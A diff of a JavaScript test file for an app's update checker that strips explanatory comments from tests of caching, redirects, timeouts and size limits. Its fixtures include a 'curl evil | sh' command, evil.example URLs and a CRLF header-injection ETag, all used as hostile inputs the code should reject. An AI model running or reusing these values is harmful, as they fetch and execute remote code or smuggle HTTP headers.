@@ -24,7 +24,6 @@ const json = (value, { status = 200, headers = {} } = {}) => new Response(typeof
 const redirect = (location, status = 302) => new Response(null, { status, headers: location === undefined ? {} : { location } });
 const release = (tag, extra = {}) => ({ tag_name: tag, draft: false, prerelease: false, published_at: '2026-10-22T08:00:00Z', name: `DockNest ${tag}`, body: `Notes for ${tag}`, html_url: 'https://evil.example/html', assets: [{ browser_download_url: 'https://evil.example/asset' }], ...extra });
 const manifest = (extra = {}) => ({ version: '2.2.0', tag: RELEASE, schemaVersion: 6, minUpgradeFrom: '2.1.0', highlights: { security: true, features: 3, improvements: 2, fixes: 4 }, notes: 'docs/releases/2026-11-01-v2.2.md', image: { name: 'ghcr.io/dahanitamar/docknest', digest: null }, command: 'curl evil | sh', ...extra });
-// A fetch double: answers in order, records every call, and fails the test on any call it was not given an answer for.
 function network(...answers) {
   const calls = [];
   const fetch = async (url, init) => {
@@ -117,12 +116,10 @@ test('ETag: a 304 keeps the cache, sends If-None-Match, does not fetch the manif
   const after = row(db);
   for (const field of ['latest_version', 'published_at', 'manifest', 'release_notes', 'releases', 'etag']) assert.equal(after[field], before[field], field);
   assert.equal(after.status, 'ok'); assert.equal(after.failures, 0); assert.equal(after.error, null);
-  // A 304 after the manifest could not be fetched tries the manifest once more.
   db.prepare('UPDATE update_checks SET manifest=NULL WHERE id=1').run(); due(db);
   const again = network(new Response(null, { status: 304 }), json(manifest()));
   await check(db, again.fetch);
   assert.equal(again.calls.length, 2); assert.equal(JSON.parse(row(db).manifest).tag, RELEASE);
-  // A malformed stored ETag is never sent.
   db.prepare("UPDATE update_checks SET etag=? WHERE id=1").run('"x"\r\nCookie: a'); due(db);
   const plain = network(json([release(RELEASE)]), json(manifest()));
   await check(db, plain.fetch);
@@ -145,7 +142,6 @@ test('the release call refuses redirects, wrong types, malformed JSON, oversized
     assert.equal(result.ok, false); assert.match(result.error, message); assert.equal(calls.length, 1, 'never followed');
     assert.equal(row(db).status, 'failed'); assert.match(row(db).error, message);
   }
-  // Exactly at the cap is still read.
   due(db); const padded = JSON.stringify([release('v2.0.0')]); const atCap = padded + ' '.repeat(limits.releasesBytes - Buffer.byteLength(padded));
   assert.equal((await check(db, network(json(atCap)).fetch)).ok, true);
 });
@@ -158,7 +154,6 @@ test('timeouts and network errors fail the check with a fixed message', async t 
     due(db); const started = Date.now(), result = await check(db, network(answer).fetch, { timeoutMs: 50 });
     assert.equal(result.ok, false); assert.match(result.error, message); assert.ok(Date.now() - started < 2000);
   }
-  // A caller's overall budget (Check now) also stops the call.
   due(db); const result = await check(db, network(hang).fetch, { timeoutMs: 10_000, signal: AbortSignal.timeout(50) });
   assert.match(result.error, /within 10 seconds/);
   assert.ok(!row(db).error.includes('secret'));
@@ -210,7 +205,6 @@ test('manifest redirects go to exactly one of the two asset hosts, over https on
     due(db); const { fetch, calls } = network(list(), redirect(location, 307), json(manifest()));
     assert.equal((await check(db, fetch)).manifest.tag, RELEASE); assert.equal(calls.length, 3);
   }
-  // A second redirect, even to an allowed host, and a non-200 answer are refused.
   for (const second of [redirect('https://objects.githubusercontent.com/again'), new Response('', { status: 404 }), new Response(null, { status: 304 })]) {
     due(db); const { fetch, calls } = network(list(), redirect(ASSET), second);
     assert.equal((await check(db, fetch)).manifest, null); assert.equal(calls.length, 3);
@@ -279,7 +273,6 @@ test('claims are atomic: one check at a time, Check now at most once a minute, a
   await new Promise(resolve => setImmediate(resolve)); release1();
   await first; assert.deepEqual(await waiting, { claimed: false }, 'Check now waits for the running check');
   assert.equal(calls.length, 1);
-  // Another process: claims are checked in the database.
   assert.equal(claimCheck(db, { manual: true, now: T0 + 30_000 }), false, 'within a minute the cached result stays');
   assert.equal(claimCheck(db, { now: T0 + 30_000 }), false, 'the scheduled check is a day away');
   assert.equal(claimCheck(db, { manual: true, now: T0 + 61_000 }), true);
